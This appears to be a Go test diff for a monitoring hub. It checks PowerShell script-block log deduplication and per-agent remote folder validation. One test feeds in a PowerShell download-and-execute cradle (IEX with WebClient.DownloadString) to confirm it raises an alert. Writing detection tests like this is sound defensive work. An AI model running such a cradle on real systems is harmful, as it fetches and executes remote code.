@@ -13,6 +13,7 @@ import (
 	"net/netip"
 	"os"
 	"path/filepath"
+	"reflect"
 	"strings"
 	"testing"
 	"time"
@@ -606,5 +607,52 @@ func TestLogThatStartsOver(t *testing.T) {
 	}
 	if e, _, _ := parseWindows(fmt.Sprintf(own, "7")); e.Kind == kCleared {
 		t.Error("anybody can write that")
+	}
+}
+
+// Seen on a real Windows Server: Get-NetFirewallRule gave 134 log lines.
+func TestOwnCodeIsNotKept(t *testing.T) {
+	h := hub(t)
+	give := func(id, text string) int {
+		n := h.devs["x"].Count
+		e, _, ok := parseWindows(winEvent("Microsoft-Windows-PowerShell/Operational", 4104, "<EventData><Data Name='ScriptBlockText'>"+text+"</Data><Data Name='ScriptBlockId'>"+id+"</Data></EventData>"))
+		if !ok {
+			t.Fatal(text)
+		}
+		h.Ingest("x", []Event{e})
+		return int(h.devs["x"].Count - n)
+	}
+	const first = "#requires -version 3.0\r\n\r\ntry { Microsoft.PowerShell.Core\\Set-StrictMode -Off } catch { }\r\n\r\n$script:MyModule = $MyInvocation.MyCommand.ScriptBlock.Module"
+	if give("a", first) != 1 || give("a", "[Parameter(ParameterSetName='ByQuery')]") != 0 || give("a", "$__cmdletization_value") != 0 {
+		t.Error("one line of it stays, and no more")
+	}
+	if give("b", "[Parameter(ParameterSetName='ByQuery')]") != 1 || give("", first) != 1 || give("c", "Get-Date") != 1 {
+		t.Error("something else is thrown away")
+	}
+	if give("a", "IEX (New-Object Net.WebClient).DownloadString('http://x')") != 1 || open(h)["bad-script"] == nil {
+		t.Error("an attack hides in it")
+	}
+}
+
+func TestFoldersOnOtherComputers(t *testing.T) {
+	h := hub(t)
+	h.devs["w"] = &Device{ID: "w", Name: "W", Kind: "agent", Agent: &AgentInfo{Arch: "windows-amd64"}}
+	h.devs["l"] = &Device{ID: "l", Name: "L", Kind: "agent", Agent: &AgentInfo{Arch: "linux-amd64"}}
+	for _, x := range [][2]string{{"windows", `\\evil\share`}, {"w", "/etc"}, {"l", `C:\x`}, {"local", `C:\x`}, {"nobody", `C:\x`}} {
+		if h.SetAfar(x[0], x[1]) == nil {
+			t.Error("takes", x)
+		}
+	}
+	if h.SetAfar("windows", "D:\\Shares") != nil || h.SetAfar("w", "D:\\Shares\\Sub\nC:\\inetpub") != nil || h.SetAfar("linux", "/srv") != nil {
+		t.Fatal("refused")
+	}
+	if l := h.afarFor("w"); !reflect.DeepEqual(l, []string{`D:\Shares`, `C:\inetpub`}) {
+		t.Error(l)
+	}
+	if l := h.afarFor("l"); !reflect.DeepEqual(l, []string{"/srv"}) {
+		t.Error(l)
+	}
+	if h.SetAfar("linux", "") != nil || len(h.afarFor("l")) != 0 || h.afarFor("l") == nil || h.afarFor("gone") == nil {
+		t.Error("an empty list has to reach the agent too")
 	}
 }
